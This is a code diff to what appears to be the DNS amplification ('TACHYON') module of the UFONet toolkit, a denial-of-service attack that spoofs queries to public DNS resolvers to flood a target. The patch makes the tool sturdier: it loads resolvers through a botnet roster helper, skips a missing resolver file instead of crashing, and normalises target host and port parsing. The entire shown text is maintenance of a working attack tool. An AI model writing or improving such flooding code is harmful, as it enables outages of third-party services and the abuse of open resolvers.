@@ -26,6 +26,7 @@ timeout = 5 # defautl timeout
 qname = "www.google.com" # default 'spoofed' query 
 
 # UFONet DNS Amplification (TACHYON)
+from core.net import target_host_port
 def randIP():
     ip = ".".join(map(str, (random.randint(0,255)for _ in range(4))))
     return ip
@@ -33,9 +34,10 @@ def randIP():
 def dnsize(ip, port, rounds):
     n=0
     try: # (DNS) Amplification attack uses publically accessible DNS servers to flood a target with DNS response traffic
-        with open(dns_file) as f: # extract OpenDNS servers from file
-            dns_d = f.read().splitlines() 
-        f.close()
+        from core._botnet import roster_for
+        dns_d, _usable = roster_for("TACHYON", dns_file, kind="dns")
+        if not _usable: # a missing file used to crash the thread
+            return
         p_num=0
         for x in range (0,int(rounds)):
             try:
@@ -59,12 +61,9 @@ def dnsize(ip, port, rounds):
 class TACHYON(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] DNS Amplification (TACHYON) is ready to fire: [" , rounds, "crystals ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            port = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            port = 443
+        # scheme/path/userinfo stripped and the port defaulted here, so a
+        # bare 'host:port' works instead of dying on UnboundLocalError
+        target, port = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
         except (OSError, socket.error, ssl.SSLError):
